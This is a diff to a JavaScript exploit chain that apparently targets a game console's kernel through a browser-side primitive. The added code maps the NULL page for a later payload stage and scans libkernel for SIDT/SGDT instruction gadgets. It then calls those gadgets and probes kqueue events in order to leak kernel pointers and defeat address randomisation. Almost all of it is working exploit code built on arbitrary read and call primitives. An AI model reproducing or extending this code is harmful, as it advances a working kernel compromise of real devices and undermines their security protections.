@@ -397,6 +397,7 @@ const SYS = {
   open: 5,
   read: 3,
   ioctl: 54,
+  fstat: 189,
 };
 const JSVALUE_UNDEFINED = new int64(0x0a, 0xfffffff7);
 const keepAlive = [];
@@ -1395,6 +1396,14 @@ let mainMf = null,
 
             mark("HX", "PAGE=" + hxPageBig.toString(16));
 
+            /* Map page 0 for stage3's low-address control structures.
+               stage3 writes to addresses 16–0x808 (NULL page).
+               MAP_FIXED=0x10 | MAP_ANON=0x1000 | MAP_PRIVATE=0x2 = 0x1012
+               PROT_READ|PROT_WRITE = 3 */
+            const page0rc = callAddr(stubAddr.get(477), [0, 0x2000, 3, 0x1012, -1, 0]);
+            mark("HX", "page0 mmap lo=" + (page0rc.lo >>> 0).toString(16) +
+                 " hi=" + (page0rc.hi >>> 0).toString(16));
+
             /* Stage 1: arm the root kqueue */
             const rootKq = hxKrw.armRootKq();
             mark("HX", "rootKq=" + rootKq);
@@ -1422,10 +1431,187 @@ let mainMf = null,
               }
               mark("HX", "PAGE scan found " + scanFound + " kptrs");
               if (seedKbase) {
-                /* Update the bridge's kernel base now that we have one */
                 hxBridgeMod.setHxKbase(seedKbase);
                 mark("HX", "bridge kbase updated from PAGE scan");
               }
+            }
+
+            /* ===== Method E: SIDT / SGDT gadget scan =====
+               SIDT is unprivileged on AMD Jaguar (no UMIP).
+               Stores 10 bytes: 2-byte limit + 8-byte IDT base (kernel VA).
+               Scan libkernel for the prefix 0F 01 and check the ModR/M + ret.
+
+               Target patterns (little-endian u32):
+                 sidt [rdi]; ret = 0F 01 0F C3 → 0xC30F010F
+                 sgdt [rdi]; ret = 0F 01 07 C3 → 0xC307010F
+                 sidt [rsi]; ret = 0F 01 0E C3 → 0xC30E010F  (arg2)
+                 sgdt [rsi]; ret = 0F 01 06 C3 → 0xC306010F  (arg2)
+                 sidt [rax]; ret = 0F 01 08 C3 → 0xC308010F
+                 sgdt [rax]; ret = 0F 01 00 C3 → 0xC300010F
+            */
+            if (!seedKbase) {
+              mark("HX", "Method E: scanning for SIDT/SGDT gadget...");
+              const lkBase = agCtx.libkernelBase;
+              const eScanLimit = off.k_scan_stage1 || 0x40000;
+              let sidtAddr = null;
+              let sidtArgSlot = 0;  /* 0=rdi (arg1), 1=rsi (arg2) */
+
+              /* Preferred patterns in priority order */
+              const patterns = [
+                { val: 0xC30F010F, label: "sidt[rdi]", slot: 0 },
+                { val: 0xC307010F, label: "sgdt[rdi]", slot: 0 },
+                { val: 0xC30E010F, label: "sidt[rsi]", slot: 1 },
+                { val: 0xC306010F, label: "sgdt[rsi]", slot: 1 },
+              ];
+
+              /* Scan at 4-byte steps using read8 — each read gives 8 bytes,
+                 we check the low u32 (offset o) and high u32 (offset o+4).
+                 This covers all 4-byte-aligned positions in ~32K reads. */
+              for (let o = 0; o < eScanLimit - 8 && !sidtAddr; o += 4) {
+                const v = p.read8(lkBase.add32(o));
+                const lo = v.low >>> 0;
+                const hi = v.hi >>> 0;
+                for (let pi = 0; pi < patterns.length; pi++) {
+                  if (lo === patterns[pi].val) {
+                    sidtAddr = lkBase.add32(o);
+                    sidtArgSlot = patterns[pi].slot;
+                    mark("HX", patterns[pi].label + " at lk+" + o.toString(16));
+                    break;
+                  }
+                  if (hi === patterns[pi].val) {
+                    sidtAddr = lkBase.add32(o + 4);
+                    sidtArgSlot = patterns[pi].slot;
+                    mark("HX", patterns[pi].label + " at lk+" + (o + 4).toString(16));
+                    break;
+                  }
+                }
+              }
+
+              if (sidtAddr) {
+                const idtBuf = new ArrayBuffer(16);
+                const idtDv = new DataView(idtBuf);
+                keepAlive.push(idtBuf, idtDv);
+                const idtBufAddr = bufAddr(idtBuf);
+                try {
+                  /* Pass buffer addr in the right argument slot */
+                  if (sidtArgSlot === 0)
+                    callAddr(sidtAddr, [idtBufAddr]);
+                  else
+                    callAddr(sidtAddr, [0, idtBufAddr]);
+                  /* Descriptor: bytes 0-1 = limit, bytes 2-9 = base address */
+                  const baseLo = idtDv.getUint32(2, true);
+                  const baseHi = idtDv.getUint32(6, true);
+                  mark("HX", "IDT/GDT base=" + baseHi.toString(16) + ":" + baseLo.toString(16) +
+                       " limit=" + idtDv.getUint16(0, true).toString(16));
+                  if ((baseHi >>> 16) === 0xffff && (baseHi & 0x8000) !== 0) {
+                    seedKbase = new int64(baseLo, baseHi);
+                    mark("HX", "kernel seed from SIDT/SGDT!");
+                    hxBridgeMod.setHxKbase(seedKbase);
+                  } else {
+                    mark("HX", "IDT/GDT base not in kernel range");
+                  }
+                } catch (e) {
+                  mark("HX", "SIDT/SGDT call failed: " + e.message);
+                }
+              } else {
+                mark("HX", "no SIDT/SGDT gadget found in libkernel (scanned " +
+                     eScanLimit.toString(16) + " bytes)");
+              }
+            }
+
+            /* ===== Method F: kevent retrieve after armRootKq =====
+               Read back pending events — kernel might put kptrs in data/udata */
+            if (!seedKbase) {
+              mark("HX", "Method F: kevent retrieve...");
+              const evOutBuf = new ArrayBuffer(256);
+              const evOutDv = new DataView(evOutBuf);
+              keepAlive.push(evOutBuf, evOutDv);
+              const evOutAddr = bufAddr(evOutBuf);
+              /* timespec {0, 0} = poll, don't block */
+              const tsBuf = new ArrayBuffer(16);
+              const tsDv = new DataView(tsBuf);
+              keepAlive.push(tsBuf, tsDv);
+              tsDv.setUint32(0, 0, true); tsDv.setUint32(4, 0, true);
+              tsDv.setUint32(8, 0, true); tsDv.setUint32(12, 0, true);
+              const tsAddr = bufAddr(tsBuf);
+
+              const evRc = callAddr(stubAddr.get(363),
+                [rootKq, 0, 0, evOutAddr, 4, tsAddr]);
+              mark("HX", "kevent retrieve rc=" + evRc.i32);
+              if (evRc.i32 > 0) {
+                for (let ev = 0; ev < evRc.i32 && ev < 4; ev++) {
+                  const base = ev * 64;
+                  for (let off = 0; off < 32; off += 8) {
+                    const lo = evOutDv.getUint32(base + off, true);
+                    const hi = evOutDv.getUint32(base + off + 4, true);
+                    if ((hi >>> 16) === 0xffff && (hi & 0x8000) !== 0 && lo !== 0) {
+                      seedKbase = new int64(lo, hi);
+                      mark("HX", "kptr from kevent retrieve ev" + ev +
+                           "+0x" + off.toString(16) + "=" +
+                           hi.toString(16) + ":" + lo.toString(16));
+                      hxBridgeMod.setHxKbase(seedKbase);
+                      break;
+                    }
+                  }
+                  if (seedKbase) break;
+                }
+              }
+              /* Dump first 64 bytes for diagnostics either way */
+              if (!seedKbase) {
+                let dump = "";
+                for (let i = 0; i < 64; i++)
+                  dump += evOutDv.getUint8(i).toString(16).padStart(2, "0");
+                mark("HX-F-DUMP", dump);
+              }
+            }
+
+            /* ===== Method G: EV_RECEIPT probe =====
+               Re-register with EV_ADD|EV_RECEIPT, kernel returns receipt
+               that may contain kernel pointers in fflags/data/udata */
+            if (!seedKbase) {
+              mark("HX", "Method G: EV_RECEIPT probe...");
+              const rcptBuf = new ArrayBuffer(64);
+              const rcptDv = new DataView(rcptBuf);
+              keepAlive.push(rcptBuf, rcptDv);
+              const rcptAddr = bufAddr(rcptBuf);
+              /* Build changelist: re-register GIDENT/0xffe9 with EV_ADD|EV_RECEIPT */
+              rcptDv.setUint32(0, 0x52544f4f, true);  /* GIDENT lo */
+              rcptDv.setUint32(4, 0x31344b50, true);   /* GIDENT hi */
+              rcptDv.setUint16(8, 0xffe9, true);       /* filter */
+              rcptDv.setUint16(10, 0x01 | 0x40, true); /* EV_ADD | EV_RECEIPT */
+
+              const rcptRc = callAddr(stubAddr.get(363),
+                [rootKq, rcptAddr, 1, rcptAddr, 1, 0]);
+              mark("HX", "EV_RECEIPT rc=" + rcptRc.i32);
+              /* Scan returned receipt for kernel pointers */
+              for (let off = 0; off < 32; off += 4) {
+                const lo = rcptDv.getUint32(off, true);
+                const hi = (off + 4 < 32) ? rcptDv.getUint32(off + 4, true) : 0;
+                if ((hi >>> 16) === 0xffff && (hi & 0x8000) !== 0 && lo > 0x1000) {
+                  if (!seedKbase) {
+                    seedKbase = new int64(lo, hi);
+                    mark("HX", "kptr from EV_RECEIPT off=0x" + off.toString(16) +
+                         "=" + hi.toString(16) + ":" + lo.toString(16));
+                    hxBridgeMod.setHxKbase(seedKbase);
+                  }
+                }
+              }
+              if (!seedKbase) {
+                let dump = "";
+                for (let i = 0; i < 32; i++)
+                  dump += rcptDv.getUint8(i).toString(16).padStart(2, "0");
+                mark("HX-G-DUMP", dump);
+              }
+            }
+
+            /* ===== Method H: PAGE hex dump for diagnostics ===== */
+            if (!seedKbase) {
+              mark("HX", "Method H: PAGE hex dump (first 256 bytes)...");
+              const pageDv = new DataView(hxPageBuf);
+              let dump = "";
+              for (let i = 0; i < 256; i++)
+                dump += pageDv.getUint8(i).toString(16).padStart(2, "0");
+              mark("HX-H-DUMP", dump);
             }
 
             /* Still no seed? */
